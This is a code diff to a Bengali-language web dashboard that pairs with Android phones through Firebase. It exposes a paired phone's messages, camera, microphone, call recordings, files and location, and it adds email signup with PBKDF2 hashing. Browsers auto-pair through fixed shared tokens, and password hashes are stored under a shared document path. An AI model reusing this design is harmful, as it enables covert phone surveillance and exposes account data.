+            </div>
+          </div>
+
+          <div>
+            <label for="webSignupPasswordInput" class="block text-[11px] font-semibold text-slate-300 mb-1">নতুন পাসওয়ার্ড <span class="text-slate-500 font-normal">(কমপক্ষে ৬ অক্ষর)</span></label>
+            <div class="relative">
+              <i class="ph ph-lock-simple absolute left-3 top-2.5 text-slate-400 text-sm"></i>
+              <input type="password" id="webSignupPasswordInput" required minlength="6" placeholder="কমপক্ষে ৬ অক্ষরের পাসওয়ার্ড দিন" class="w-full bg-slate-950 border border-slate-700 focus:border-cyan-500 rounded-xl pl-9 pr-10 py-2 text-xs text-white placeholder:text-slate-500 focus:outline-none transition-colors" />
+              <button type="button" onclick="toggleWebPasswordVisibility('webSignupPasswordInput', 'webSignupPassEyeIcon')" aria-label="Toggle password visibility" class="absolute right-2.5 top-2 text-slate-400 hover:text-slate-200">
+                <i id="webSignupPassEyeIcon" class="ph ph-eye text-base"></i>
+              </button>
+            </div>
+          </div>
+
+          <div>
+            <label for="webSignupConfirmPasswordInput" class="block text-[11px] font-semibold text-slate-300 mb-1">পাসওয়ার্ড নিশ্চিত করুন</label>
+            <div class="relative">
+              <i class="ph ph-lock-key absolute left-3 top-2.5 text-slate-400 text-sm"></i>
+              <input type="password" id="webSignupConfirmPasswordInput" required minlength="6" placeholder="পাসওয়ার্ডটি আবার লিখুন" class="w-full bg-slate-950 border border-slate-700 focus:border-cyan-500 rounded-xl pl-9 pr-10 py-2 text-xs text-white placeholder:text-slate-500 focus:outline-none transition-colors" />
+              <button type="button" onclick="toggleWebPasswordVisibility('webSignupConfirmPasswordInput', 'webSignupConfirmEyeIcon')" aria-label="Toggle confirm password visibility" class="absolute right-2.5 top-2 text-slate-400 hover:text-slate-200">
+                <i id="webSignupConfirmEyeIcon" class="ph ph-eye text-base"></i>
+              </button>
+            </div>
+          </div>
+
+          <button type="submit" id="btnWebEmailSignupSubmit" class="w-full py-2.5 px-4 rounded-xl bg-gradient-to-r from-emerald-600 to-teal-600 hover:from-emerald-500 hover:to-teal-500 text-white font-bold text-xs flex items-center justify-center gap-2 shadow-lg shadow-emerald-600/25 transition-all active:scale-95">
+            <i class="ph ph-user-plus text-base"></i>
+            <span>নতুন অ্যাকাউন্ট তৈরি করুন</span>
+          </button>
+        </form>
+
+        <div class="relative flex items-center justify-center">
+          <div class="border-t border-slate-800 w-full"></div>
+          <span class="px-3 bg-slate-900 text-[10px] uppercase tracking-wider text-slate-500 font-semibold whitespace-nowrap">অথবা ১-ক্লিকে Google</span>
+          <div class="border-t border-slate-800 w-full"></div>
+        </div>
+
+        <!-- Option 2: Select Any Google Account -->
         <div>
           <button type="button" onclick="handleWebGoogleSignIn(true)" class="w-full py-2.5 px-4 rounded-xl bg-white hover:bg-slate-100 text-slate-900 font-bold text-xs flex items-center justify-center gap-2.5 shadow-md transition-all active:scale-95">
             <svg class="w-4 h-4" viewBox="0 0 24 24">
@@ -2139,44 +2432,6 @@
             <span>যেকোনো Google অ্যাকাউন্ট বেছে নিন</span>
           </button>
         </div>
-
-        <div class="relative flex items-center justify-center">
-          <div class="border-t border-slate-800 w-full"></div>
-          <span class="px-3 bg-slate-900 text-[10px] uppercase tracking-wider text-slate-500 font-semibold whitespace-nowrap">অথবা ইমেইল দিয়ে লগইন / রেজিস্টার</span>
-          <div class="border-t border-slate-800 w-full"></div>
-        </div>
-
-        <!-- Option 2: Any Email / Password / Quick Email Sign-In Form -->
-        <form id="webAnyAccountLoginForm" onsubmit="handleAnyAccountLoginSubmit(event)" class="space-y-3">
-          <div>
-            <label for="webLoginEmailInput" class="block text-[11px] font-semibold text-slate-300 mb-1">ইমেইল অ্যাড্রেস (যেকোনো অ্যাকাউন্ট)</label>
-            <div class="relative">
-              <i class="ph ph-envelope-simple absolute left-3 top-2.5 text-slate-400 text-sm"></i>
-              <input type="email" id="webLoginEmailInput" required placeholder="name@gmail.com বা আপনার ইমেইল" class="w-full bg-slate-950 border border-slate-700 focus:border-cyan-500 rounded-xl pl-9 pr-3 py-2 text-xs text-white placeholder:text-slate-500 focus:outline-none transition-colors" />
-            </div>
-          </div>
-
-          <div>
-            <label for="webLoginNameInput" class="block text-[11px] font-semibold text-slate-300 mb-1">আপনার নাম <span class="text-slate-500 font-normal">(ঐচ্ছিক)</span></label>
-            <div class="relative">
-              <i class="ph ph-user absolute left-3 top-2.5 text-slate-400 text-sm"></i>
-              <input type="text" id="webLoginNameInput" placeholder="যেমন: Rakib Hasan" class="w-full bg-slate-950 border border-slate-700 focus:border-cyan-500 rounded-xl pl-9 pr-3 py-2 text-xs text-white placeholder:text-slate-500 focus:outline-none transition-colors" />
-            </div>
-          </div>
-
-          <div>
-            <label for="webLoginPasswordInput" class="block text-[11px] font-semibold text-slate-300 mb-1">পাসওয়ার্ড <span class="text-slate-500 font-normal">(Firebase Auth-এর জন্য ঐচ্ছিক)</span></label>
-            <div class="relative">
-              <i class="ph ph-lock-simple absolute left-3 top-2.5 text-slate-400 text-sm"></i>
-              <input type="password" id="webLoginPasswordInput" placeholder="কমপক্ষে ৬ অক্ষর (খালি রাখলেও লগইন হবে)" class="w-full bg-slate-950 border border-slate-700 focus:border-cyan-500 rounded-xl pl-9 pr-3 py-2 text-xs text-white placeholder:text-slate-500 focus:outline-none transition-colors" />
-            </div>
-          </div>
-
-          <button type="submit" id="btnWebEmailLoginSubmit" class="w-full py-2.5 px-4 rounded-xl bg-gradient-to-r from-blue-600 to-cyan-600 hover:from-blue-500 hover:to-cyan-500 text-white font-bold text-xs flex items-center justify-center gap-2 shadow-lg shadow-blue-600/25 transition-all active:scale-95">
-            <i class="ph ph-sign-in text-base"></i>
-            <span>এই অ্যাকাউন্ট দিয়ে লগইন করুন</span>
-          </button>
-        </form>
 
         <!-- Saved / Recent Accounts Quick Switcher -->
         <div id="webSavedAccountsSection" class="hidden pt-3 border-t border-slate-800 space-y-2">
@@ -2546,11 +2801,11 @@ git push origin main</pre>
       return (window.PulseFirebase && window.PulseFirebase.db) ? window.PulseFirebase.db : null;
     }
 
-    // 1. Initialize Dynamic Pairing QR Code with 60-Second Security Timeout & Optional Auto-Refresh
+    // 1. Initialize Dynamic Pairing QR Code with 60-Second Security Timeout & Auto-Refresh (Enabled by default for continuous pairing)
     let qrInstance = null;
     let qrTimerInterval = null;
     let qrSecondsRemaining = 60;
-    let qrAutoRefreshEnabled = false;
+    let qrAutoRefreshEnabled = true;
     let pairingSessionStatus = "PENDING"; // "PENDING" | "CONNECTED" | "EXPIRED"
 
     function getQrUiTargets() {
@@ -2839,12 +3094,27 @@ git push origin main</pre>
     let pairingSessionUnsubscribes = [];
     let currentPairingSessionId = null;
     let pairingListenStartedAtMs = Date.now();
+    let hubPairingUnsubscribes = [];
+    let hubBaselineCaptured = {};
+    let hubLastHandledSignature = {};
+    let hubPairingRetryTimer = null;
 
     function cleanupPairingListeners() {
       pairingSessionUnsubscribes.forEach(unsub => {
         try { if (typeof unsub === "function") unsub(); } catch (_) {}
       });
       pairingSessionUnsubscribes = [];
+    }
+
+    function cleanupPersistentHubPairingListeners() {
+      if (hubPairingRetryTimer) {
+        clearTimeout(hubPairingRetryTimer);
+        hubPairingRetryTimer = null;
+      }
+      hubPairingUnsubscribes.forEach(unsub => {
+        try { if (typeof unsub === "function") unsub(); } catch (_) {}
+      });
+      hubPairingUnsubscribes = [];
     }
 
     function getFirestoreTimeMillis(val) {
@@ -2856,10 +3126,79 @@ git push origin main</pre>
       return 0;
     }
 
+    function buildPairingSignature(data, token) {
+      const sid = (data && data.sessionId) ? String(data.sessionId) : token;
+      const nonce = (data && data.pairingNonce) ? String(data.pairingNonce) : "";
+      const tsMs = (data && Number(data.connectedAtMs)) || getFirestoreTimeMillis(data?.connectedAt) || getFirestoreTimeMillis(data?.createdAt) || 0;
+      return `${sid}|${nonce}|${tsMs}`;
+    }
+
+    // Persistent 1-Click Instant Connect Hub listener — stays active across timeouts, reloads, and repeated connections!
+    function attachPersistentHubPairingListener() {
+      cleanupPersistentHubPairingListeners();
+      const hubTokens = ["pulse_pair_instant_one_shot", "pulse_pair_simulation_instant"];
+      const attachAtMs = Date.now();
+
+      withPulseFirebase((fb) => {
+        try {
+          const { db, doc, onSnapshot } = fb;
+          hubTokens.forEach((token) => {
+            try {
+              const unsub = onSnapshot(doc(db, "pairing_sessions", token), (snap) => {
+                if (!snap.exists()) {
+                  hubBaselineCaptured[token] = true;
+                  return;
+                }
+                const data = snap.data();
+                if (!data || data.status !== "CONNECTED") {
+                  hubBaselineCaptured[token] = true;
+                  return;
+                }
+
+                const sig = buildPairingSignature(data, token);
+                if (!hubBaselineCaptured[token]) {
+                  hubBaselineCaptured[token] = true;
+                  // Check if phone tapped 1-Click Connect right before browser loaded (using client-epoch connectedAtMs when present to prevent server clock skew)
+                  const phoneTs = Number(data.connectedAtMs) || getFirestoreTimeMillis(data.connectedAt) || getFirestoreTimeMillis(data.createdAt) || 0;
+                  const isFreshOnBoot = phoneTs > 0 && (attachAtMs - phoneTs) <= 45000 && (attachAtMs - phoneTs) >= -60000;
+                  if (activePairedSessionId || !isFreshOnBoot) {
+                    hubLastHandledSignature[token] = sig;
+                    return;
+                  }
+                }
+
+                if (hubLastHandledSignature[token] === sig) {
+                  return;
+                }
+                hubLastHandledSignature[token] = sig;
+                handleSuccessfulScreenPairing(data, token);
+              }, (err) => {
+                console.warn("Persistent hub pairing listener error (" + token + "):", err);
+                if (!hubPairingRetryTimer) {
+                  hubPairingRetryTimer = setTimeout(() => {
+                    hubPairingRetryTimer = null;
+                    attachPersistentHubPairingListener();
+                  }, 3500);
+                }
+              });
+              hubPairingUnsubscribes.push(unsub);
+            } catch (err) {
+              console.warn("Hub snapshot setup error:", err);
+            }
+          });
+        } catch (err) {
+          console.warn("Persistent hub pairing init error:", err);
+        }
+      });
+    }
+
     function listenForMobileCameraPairing(sessionId) {
       currentPairingSessionId = sessionId;
       pairingListenStartedAtMs = Date.now();
       cleanupPairingListeners();
+      if (hubPairingUnsubscribes.length === 0) {
+        attachPersistentHubPairingListener();
+      }
 
       withPulseFirebase((fb) => {
         try {
@@ -2872,33 +3211,41 @@ git push origin main</pre>
             createdAt: serverTimestamp()
           }, { merge: true }).catch(() => {});
 
-          const tokensToWatch = [sessionId, "pulse_pair_instant_one_shot", "pulse_pair_simulation_instant"];
-          tokensToWatch.forEach((token) => {
-            try {
-              const unsub = onSnapshot(doc(db, "pairing_sessions", token), (snap) => {
-                if (!snap.exists()) return;
-                const data = snap.data();
-                if (!data || data.status !== "CONNECTED") return;
-
-                // Prevent stale instant-one-shot documents from prior days from auto-firing on page load
-                if (token !== sessionId) {
-                  const connectedMs = getFirestoreTimeMillis(data.connectedAt) || getFirestoreTimeMillis(data.createdAt);
-                  if (connectedMs > 0 && connectedMs < pairingListenStartedAtMs - 15000) {
-                    return;
-                  }
-                }
-
-                handleSuccessfulScreenPairing(data, token);
-              }, (err) => {
-                console.warn("Pairing snapshot listener notice (" + token + "):", err);
-              });
-              pairingSessionUnsubscribes.push(unsub);
-            } catch (err) {
-              console.warn("Snapshot setup error:", err);
-            }
+          const unsub = onSnapshot(doc(db, "pairing_sessions", sessionId), (snap) => {
+            if (!snap.exists()) return;
+            const data = snap.data();
+            if (!data || data.status !== "CONNECTED") return;
+            handleSuccessfulScreenPairing(data, sessionId);
+          }, (err) => {
+            console.warn("Pairing snapshot listener notice (" + sessionId + "):", err);
           });
+          pairingSessionUnsubscribes.push(unsub);
         } catch (err) {
           console.warn("Error initializing mobile camera pairing listener:", err);
+        }
+      });
+    }
+
+    function ensureQrGraphicPopulated(optionalToken) {
+      const token = optionalToken || currentPairingSessionId || ("pulse_pair_" + Math.random().toString(36).substring(2, 10));
+      currentPairingSessionId = token;
+      const targets = getQrUiTargets().filter((t) => t.container);
+      targets.forEach((t) => {
+        const hasGraphic = t.container.querySelector("canvas") || t.container.querySelector("img");
+        if (!hasGraphic && typeof QRCode !== "undefined") {
+          try {
+            t.container.innerHTML = "";
+            new QRCode(t.container, {
+              text: token,
+              width: 240,
+              height: 240,
+              colorDark: "#000000",
+              colorLight: "#ffffff",
+              correctLevel: QRCode.CorrectLevel.H
+            });
+            if (t.tokenDisplay) t.tokenDisplay.innerText = token;
+            if (t.badge) t.badge.style.display = "flex";
+          } catch (_) {}
         }
       });
     }
@@ -2913,6 +3260,9 @@ git push origin main</pre>
       const inlineBtn = document.getElementById("btnInlineSimulatePair");
       const inlineLabel = document.getElementById("inlinePairBtnLabel");
 
+      // Prevent duplicate listener accumulation across repeated connections / switches
+      cleanupActiveSessionFeatureListeners();
+
       activePairedSessionId = pairedSessionId;
       activePairedDeviceName = deviceName;
       isUsingRealPairedInbox = true;
@@ -2921,9 +3271,15 @@ git push origin main</pre>
         localStorage.setItem(PAIRED_DEVICE_STORAGE_KEY, deviceName);
       } catch (_) {}
 
+      ensureQrGraphicPopulated(pairedSessionId);
+
       getQrUiTargets().forEach((t) => {
         if (t.laser) t.laser.classList.remove("qr-scanning-laser-active");
         if (t.box) t.box.classList.remove("ring-4", "ring-cyan-500/40");
+        if (t.expiredOverlay) {
+          t.expiredOverlay.classList.add("opacity-0", "pointer-events-none", "scale-95");
+          t.expiredOverlay.classList.remove("opacity-100", "pointer-events-auto", "scale-100");
+        }
         if (t.successOverlay) {
           const devText = t.successOverlay.querySelector("p");
           if (devText) devText.innerText = deviceName;
@@ -2939,6 +3295,9 @@ git push origin main</pre>
       pairingSessionStatus = "CONNECTED";
       clearQrTimer();
       cleanupPairingListeners();
+      if (hubPairingUnsubscribes.length === 0) {
+        attachPersistentHubPairingListener();
+      }
 
       if (!isSilentResume) {
         playQrScanConfirmationSound();
@@ -2988,6 +3347,7 @@ git push origin main</pre>
       selectedPinnedRecordingId = null;
       activeCallLogPermissionState = "UNKNOWN";
       resetRemoteFileManagerState();
+      resetRemoteDeviceAppsState();
       hasInitializedMessages = true;
       activeSelectedSender = null;
       renderLiveMessenger();
@@ -3016,6 +3376,7 @@ git push origin main</pre>
         attachPairingSessionCallRecorderStateListener(pairedSessionId);
         attachPairingSessionFileManagerListener(pairedSessionId);
         attachPairingSessionFileTransferListener(pairedSessionId);
+        attachPairingSessionAppsListener(pairedSessionId);
       }
 
       // Only attach per-user Firestore listener if browser Auth matches the phone's Firebase Auth UID
@@ -3067,6 +3428,10 @@ git push origin main</pre>
           ...prev,
           ...entry,
           deviceName: entry.deviceName || prev.deviceName || "Android Phone",
+          appVersion: entry.appVersion || prev.appVersion || "",
+          osVersion: entry.osVersion || prev.osVersion || "",
+          firstInstalledAtMs: Number(entry.firstInstalledAtMs) || Number(prev.firstInstalledAtMs) || 0,
+          isPaired: typeof entry.isPaired === "boolean" ? entry.isPaired : (typeof prev.isPaired === "boolean" ? prev.isPaired : true),
           batteryLevel: typeof entry.batteryLevel === "number" && entry.batteryLevel >= 0 ? entry.batteryLevel : (prev.batteryLevel ?? -1),
           latitude: typeof entry.latitude === "number" ? entry.latitude : (prev.latitude ?? null),
           longitude: typeof entry.longitude === "number" ? entry.longitude : (prev.longitude ?? null),
@@ -3080,6 +3445,10 @@ git push origin main</pre>
           sessionId: entry.sessionId,
           deviceId: entry.deviceId || "",
           deviceName: entry.deviceName || "Android Phone",
+          appVersion: entry.appVersion || "",
+          osVersion: entry.osVersion || "",
+          firstInstalledAtMs: Number(entry.firstInstalledAtMs) || 0,
+          isPaired: typeof entry.isPaired === "boolean" ? entry.isPaired : true,
           batteryLevel: typeof entry.batteryLevel === "number" ? entry.batteryLevel : -1,
           isCharging: Boolean(entry.isCharging),
           isOnline: entry.isOnline !== false,
@@ -3098,7 +3467,7 @@ git push origin main</pre>
     function getMergedMultiDevices() {
       const map = new Map();
       pairedDevicesList.forEach((d) => {
-        map.set(d.sessionId, { ...d, isPinnedPaired: true });
+        map.set(d.sessionId, { ...d, isPinnedPaired: true, isPaired: true });
       });
       hubDiscoveredDevices.forEach((hd) => {
         if (!hd || !hd.sessionId) return;
@@ -3108,6 +3477,10 @@ git push origin main</pre>
             ...existing,
             deviceId: hd.deviceId || existing.deviceId,
             deviceName: hd.deviceName || existing.deviceName,
+            appVersion: hd.appVersion || existing.appVersion || "",
+            osVersion: hd.osVersion || existing.osVersion || "",
+            firstInstalledAtMs: Math.max(Number(existing.firstInstalledAtMs) || 0, Number(hd.firstInstalledAtMs) || 0),
+            isPaired: typeof hd.isPaired === "boolean" ? hd.isPaired : Boolean(existing.isPaired),
             batteryLevel: typeof hd.batteryLevel === "number" && hd.batteryLevel >= 0 ? hd.batteryLevel : existing.batteryLevel,
             isCharging: Boolean(hd.isCharging),
             isOnline: Boolean(hd.isOnline),
@@ -3155,14 +3528,24 @@ git push origin main</pre>
                 const d = docSnap.data() || {};
                 const sid = (d.sessionId || "").trim();
                 if (!sid) return;
-                const seenMs = Number(d.lastSeenMs) || getFirestoreTimeMillis(d.lastSeenAt) || 0;
+                const seenMs = Math.max(
+                  Number(d.lastSeenMs) || 0,
+                  getFirestoreTimeMillis(d.updatedAt) || 0,
+                  getFirestoreTimeMillis(d.lastSeenAt) || 0
+                );
                 const online = Boolean(d.isOnline) && (seenMs === 0 || (now - seenMs) < 360000);
                 const latNum = typeof d.latitude === "number" && Number.isFinite(d.latitude) ? d.latitude : null;
                 const lngNum = typeof d.longitude === "number" && Number.isFinite(d.longitude) ? d.longitude : null;
+                const firstInstallMs = Number(d.firstInstalledAtMs) || getFirestoreTimeMillis(d.createdAt) || 0;
+                const pairedFlag = typeof d.isPaired === "boolean" ? d.isPaired : !sid.startsWith("pulse_pair_dev_");
                 found.push({
                   deviceId: d.deviceId || docSnap.id,
                   sessionId: sid,
                   deviceName: d.deviceName || "Android Phone",
+                  appVersion: typeof d.appVersion === "string" ? d.appVersion : "",
+                  osVersion: typeof d.osVersion === "string" ? d.osVersion : "",
+                  firstInstalledAtMs: firstInstallMs,
+                  isPaired: pairedFlag,
                   batteryLevel: typeof d.batteryLevel === "number" ? d.batteryLevel : -1,
                   isCharging: Boolean(d.isCharging),
                   isOnline: online,
@@ -3184,9 +3567,15 @@ git push origin main</pre>
               if (typeof renderDeviceLocationMapSection === "function") {
                 renderDeviceLocationMapSection();
               }
+              if (typeof renderAdminPanel === "function") {
+                renderAdminPanel();
+              }
             },
             (err) => {
               console.warn("Hub connected devices listener notice:", err);
+              setTimeout(() => {
+                attachConnectedDevicesHubListener();
+              }, 4000);
             }
           );
         } catch (err) {
@@ -3206,7 +3595,8 @@ git push origin main</pre>
         pairedCallRecordingsUnsubscribe,
         pairedCallRecorderStateUnsubscribe,
         pairedFileManagerUnsubscribe,
-        pairedFileTransferUnsubscribe
+        pairedFileTransferUnsubscribe,
+        pairedAppsUnsubscribe
       ].forEach((fn) => {
         try { if (typeof fn === "function") fn(); } catch (_) {}
       });
@@ -3220,6 +3610,7 @@ git push origin main</pre>
       pairedCallRecorderStateUnsubscribe = null;
       pairedFileManagerUnsubscribe = null;
       pairedFileTransferUnsubscribe = null;
+      pairedAppsUnsubscribe = null;
     }
 
     function switchActivePairedDevice(sessionId, explicitName) {
@@ -3249,6 +3640,13 @@ git push origin main</pre>
       if (ev && typeof ev.stopPropagation === "function") ev.stopPropagation();
       pairedDevicesList = pairedDevicesList.filter(d => d.sessionId !== sessionId);
       savePairedDevicesList();
+
+      // Allow instant reconnect from the same device if re-triggered right after disconnecting
+      Object.keys(hubLastHandledSignature).forEach((k) => {
+        if (String(hubLastHandledSignature[k] || "").startsWith(sessionId + "|")) {
+          delete hubLastHandledSignature[k];
+        }
+      });
 
       if (activePairedSessionId === sessionId) {
         if (pairedDevicesList.length > 0) {
@@ -3370,6 +3768,9 @@ git push origin main</pre>
       if (typeof renderDeviceLocationMapSection === "function") {
         renderDeviceLocationMapSection();
       }
+      if (typeof scheduleAdminPanelRefresh === "function") {
+        scheduleAdminPanelRefresh();
+      }
     }
 
     // Displays user-friendly error UI with a Retry button inside QR container
@@ -3402,9 +3803,15 @@ git push origin main</pre>
       if (modal.classList.contains("hidden")) {
         modal.classList.remove("hidden");
         const modalQr = document.getElementById("qrcode");
-        const needsQrInit = !modalQr || (!modalQr.querySelector("canvas") && !modalQr.querySelector("img")) || pairingSessionStatus === "EXPIRED";
-        if (needsQrInit) {
-          setTimeout(initQrCode, 100);
+        const hasQrGraphic = modalQr && (modalQr.querySelector("canvas") || modalQr.querySelector("img"));
+        if (!hasQrGraphic || pairingSessionStatus === "EXPIRED") {
+          setTimeout(() => {
+            if (activePairedSessionId && pairingSessionStatus === "CONNECTED") {
+              ensureQrGraphicPopulated(activePairedSessionId);
+            } else {
+              initQrCode();
+            }
+          }, 100);
         }
         if (currentModalView === "ANALYTICS") {
           setTimeout(renderD3SmsAnalytics, 150);
@@ -3669,46 +4076,8 @@ git push origin main</pre>
       const inlineBtn = document.getElementById("btnInlineSimulatePair");
       const inlineLabel = document.getElementById("inlinePairBtnLabel");
 
-      if (pairedMessagesUnsubscribe) {
-        try { pairedMessagesUnsubscribe(); } catch (_) {}
-        pairedMessagesUnsubscribe = null;
-      }
-      if (pairedNotificationsUnsubscribe) {
-        try { pairedNotificationsUnsubscribe(); } catch (_) {}
-        pairedNotificationsUnsubscribe = null;
-      }
-      if (pairedCameraUnsubscribe) {
-        try { pairedCameraUnsubscribe(); } catch (_) {}
-        pairedCameraUnsubscribe = null;
-      }
-      if (pairedMicUnsubscribe) {
-        try { pairedMicUnsubscribe(); } catch (_) {}
-        pairedMicUnsubscribe = null;
-      }
-      if (pairedCallLogsUnsubscribe) {
-        try { pairedCallLogsUnsubscribe(); } catch (_) {}
-        pairedCallLogsUnsubscribe = null;
-      }
-      if (pairedCallSessionMetaUnsubscribe) {
-        try { pairedCallSessionMetaUnsubscribe(); } catch (_) {}
-        pairedCallSessionMetaUnsubscribe = null;
-      }
-      if (pairedCallRecordingsUnsubscribe) {
-        try { pairedCallRecordingsUnsubscribe(); } catch (_) {}
-        pairedCallRecordingsUnsubscribe = null;
-      }
-      if (pairedCallRecorderStateUnsubscribe) {
-        try { pairedCallRecorderStateUnsubscribe(); } catch (_) {}
-        pairedCallRecorderStateUnsubscribe = null;
-      }
-      if (pairedFileManagerUnsubscribe) {
-        try { pairedFileManagerUnsubscribe(); } catch (_) {}
-        pairedFileManagerUnsubscribe = null;
-      }
-      if (pairedFileTransferUnsubscribe) {
-        try { pairedFileTransferUnsubscribe(); } catch (_) {}
-        pairedFileTransferUnsubscribe = null;
-      }
+      cleanupActiveSessionFeatureListeners();
+      const prevSid = activePairedSessionId;
       activePairedSessionId = null;
       activePairedDeviceName = null;
       isUsingRealPairedInbox = false;
@@ -3720,12 +4089,20 @@ git push origin main</pre>
       selectedPinnedRecordingId = null;
       activeCallLogPermissionState = "UNKNOWN";
       resetRemoteFileManagerState();
+      resetRemoteDeviceAppsState();
       setSocialAppFilter("ALL");
       renderLiveNotificationFeed();
       renderCallHistoryList();
       renderCallRecordingsSection();
       resetRemoteCameraUi();
       resetRemoteMicUi();
+      if (prevSid) {
+        Object.keys(hubLastHandledSignature).forEach((k) => {
+          if (String(hubLastHandledSignature[k] || "").startsWith(prevSid + "|")) {
+            delete hubLastHandledSignature[k];
+          }
+        });
+      }
       try {
         localStorage.removeItem(PAIRED_SESSION_STORAGE_KEY);
         localStorage.removeItem(PAIRED_DEVICE_STORAGE_KEY);
@@ -3755,6 +4132,9 @@ git push origin main</pre>
       renderMultiDeviceSwitcherBar();
       if (typeof renderDeviceLocationMapSection === "function") {
         renderDeviceLocationMapSection();
+      }
+      if (hubPairingUnsubscribes.length === 0) {
+        attachPersistentHubPairingListener();
       }
       initQrCode();
     }
@@ -3909,9 +4289,45 @@ git push origin main</pre>
       showModalToast("অ্যাকাউন্ট পরিবর্তন সফল!", `${target.email} দিয়ে লগইন করা হয়েছে।`);
     }
 
-    function openWebAccountModal(noticeMsg) {
+    let currentWebAccountAuthTab = "LOGIN";
+
+    function setWebAccountAuthTab(tab) {
+      currentWebAccountAuthTab = tab === "SIGNUP" ? "SIGNUP" : "LOGIN";
+      const loginTab = document.getElementById("tabWebAuthLogin");
+      const signupTab = document.getElementById("tabWebAuthSignup");
+      const loginForm = document.getElementById("webAnyAccountLoginForm");
+      const signupForm = document.getElementById("webAnyAccountSignupForm");
+      const isSignup = currentWebAccountAuthTab === "SIGNUP";
+      if (loginTab) {
+        loginTab.className = isSignup
+          ? "py-2 rounded-lg text-xs font-semibold text-slate-300 hover:text-white transition-all"
+          : "py-2 rounded-lg text-xs font-bold bg-blue-600 text-white shadow transition-all";
+      }
+      if (signupTab) {
+        signupTab.className = isSignup
+          ? "py-2 rounded-lg text-xs font-bold bg-emerald-600 text-white shadow transition-all"
+          : "py-2 rounded-lg text-xs font-semibold text-slate-300 hover:text-white transition-all";
+      }
+      if (loginForm) loginForm.classList.toggle("hidden", isSignup);
+      if (signupForm) signupForm.classList.toggle("hidden", !isSignup);
+      showWebLoginFeedback("", "");
+    }
+
+    function toggleWebPasswordVisibility(inputId, iconId) {
+      const inp = document.getElementById(inputId);
+      const icon = document.getElementById(iconId);
+      if (!inp) return;
+      const show = inp.type === "password";
+      inp.type = show ? "text" : "password";
+      if (icon) {
+        icon.className = show ? "ph ph-eye-slash text-base" : "ph ph-eye text-base";
+      }
+    }
+
+    function openWebAccountModal(noticeMsg, initialTab) {
       const modal = document.getElementById("webAccountLoginModal");
       if (!modal) return;
+      setWebAccountAuthTab(initialTab === "SIGNUP" ? "SIGNUP" : "LOGIN");
       showWebLoginFeedback(noticeMsg || "", noticeMsg ? "info" : "");
       renderSavedWebAccountsList();
       modal.classList.remove("hidden");
@@ -4000,79 +4416,380 @@ git push origin main</pre>
       openWebAccountModal("এই প্রিভিউ ব্রাউজারে Google পপআপ অনুমোদিত না হলে, নিচে যেকোনো ইমেইল ও নাম দিয়ে সরাসরি লগইন করুন।");
     }
 
-    // Handles logging in or signing up with ANY email/password or instant email account
-    async function handleAnyAccountLoginSubmit(e) {
-      if (e) e.preventDefault();
-      const emailInput = document.getElementById("webLoginEmailInput");
-      const nameInput = document.getElementById("webLoginNameInput");
-      const passwordInput = document.getElementById("webLoginPasswordInput");
-      const submitBtn = document.getElementById("btnWebEmailLoginSubmit");
+    function bytesToHexWeb(bytes) {
+      return Array.from(bytes).map(b => b.toString(16).padStart(2, "0")).join("");
+    }
 
-      const email = (emailInput?.value || "").trim();
-      const rawName = (nameInput?.value || "").trim();
-      const password = passwordInput?.value || "";
+    function hexToBytesWeb(hex) {
+      const clean = String(hex || "").trim();
+      if (!clean || clean.length % 2 !== 0) return null;
+      const out = new Uint8Array(clean.length / 2);
+      for (let i = 0; i < out.length; i++) {
+        const v = parseInt(clean.slice(i * 2, i * 2 + 2), 16);
+        if (Number.isNaN(v)) return null;
+        out[i] = v;
+      }
+      return out;
+    }
 
+    function timingSafeHexEqualWeb(a, b) {
+      const s1 = String(a || "");
+      const s2 = String(b || "");
+      if (s1.length === 0 || s1.length !== s2.length) return false;
+      let diff = 0;
+      for (let i = 0; i < s1.length; i++) {
+        diff |= s1.charCodeAt(i) ^ s2.charCodeAt(i);
+      }
+      return diff === 0;
+    }
+
+    async function deriveWebAccountKey(emailLower) {
+      const buf = await crypto.subtle.digest("SHA-256", new TextEncoder().encode(emailLower));
+      return "acct_" + bytesToHexWeb(new Uint8Array(buf)).slice(0, 32);
+    }
+
+    async function deriveWebPbkdf2Hash(password, saltHex) {
+      const saltBytes = hexToBytesWeb(saltHex);
+      if (!saltBytes) return "";
+      const baseKey = await crypto.subtle.importKey(
+        "raw",
+        new TextEncoder().encode(password),
+        "PBKDF2",
+        false,
+        ["deriveBits"]
+      );
+      const bits = await crypto.subtle.deriveBits(
+        { name: "PBKDF2", salt: saltBytes, iterations: 100000, hash: "SHA-256" },
+        baseKey,
+        256
+      );
+      return bytesToHexWeb(new Uint8Array(bits));
+    }
+
+    async function fetchCloudEmailAccountRecord(fb, accountKey) {
+      if (!fb || !fb.db || !fb.getDoc) return null;
+      try {
+        const snap = await fb.getDoc(
+          fb.doc(fb.db, "pairing_sessions", "pulse_pair_instant_one_shot", "accounts", accountKey)
+        );
+        return snap.exists() ? (snap.data() || null) : null;
+      } catch (err) {
+        console.warn("Account directory fetch notice:", err);
+        return null;
+      }
+    }
+
+    async function saveCloudEmailAccountRecord(fb, record, isCreate) {
+      if (!fb || !fb.db || !fb.setDoc) return false;
+      try {
+        const ref = fb.doc(fb.db, "pairing_sessions", "pulse_pair_instant_one_shot", "accounts", record.accountKey);
+        if (isCreate) {
+          await fb.setDoc(ref, {
+            accountKey: record.accountKey,
+            email: record.email,
+            displayName: record.displayName,
+            passwordSalt: record.passwordSalt,
+            passwordHash: record.passwordHash,
+            authProvider: record.authProvider || "EMAIL_PASSWORD",
+            firebaseUid: record.firebaseUid || null,
+            createdAtMs: record.createdAtMs,
+            lastLoginAtMs: record.lastLoginAtMs,
+            updatedAt: fb.serverTimestamp()
+          });
+        } else {
+          await fb.setDoc(ref, {
+            displayName: record.displayName,
+            lastLoginAtMs: record.lastLoginAtMs,
+            firebaseUid: record.firebaseUid || null,
+            authProvider: record.authProvider || "EMAIL_PASSWORD",
+            updatedAt: fb.serverTimestamp()
+          }, { merge: true });
+        }
+        return true;
+      } catch (err) {
+        console.warn("Account directory save notice:", err);
+        return false;
+      }
+    }
+
+    async function handleWebForgotPassword() {
+      const email = (document.getElementById("webLoginEmailInput")?.value || "").trim().toLowerCase();
       if (!email || !/^[^\s@]+@[^\s@]+\.[^\s@]+$/.test(email)) {
-        showWebLoginFeedback("দয়া করে একটি সঠিক ইমেইল অ্যাড্রেস লিখুন।", "error");
+        showWebLoginFeedback("পাসওয়ার্ড রিসেট লিংক পেতে আগে উপরে আপনার জিমেইল / ইমেইল লিখুন।", "error");
+        return;
+      }
